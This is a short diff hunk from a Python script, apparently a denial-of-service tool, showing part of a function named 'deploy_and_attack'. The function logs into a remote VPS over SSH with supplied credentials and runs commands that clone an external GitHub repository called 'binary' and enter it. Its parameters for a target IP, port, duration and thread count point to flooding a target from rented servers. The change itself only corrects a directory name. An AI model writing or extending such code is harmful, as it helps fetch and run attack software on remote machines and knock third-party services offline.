@@ -103,7 +103,7 @@ def deploy_and_attack(vps_ip, username, password, ip, port, time_sec, threads):
         ssh.connect(vps_ip, username=username, password=password, port=22, timeout=10)
         # Use repo dir consistently and log path consistent
         commands = (
-            "if [ ! -d mrxyt ]; then "
+            "if [ ! -d binary ]; then "
             "git clone https://github.com/rajajiiooo/binary.git; "
             "fi && "
             "cd binary && "
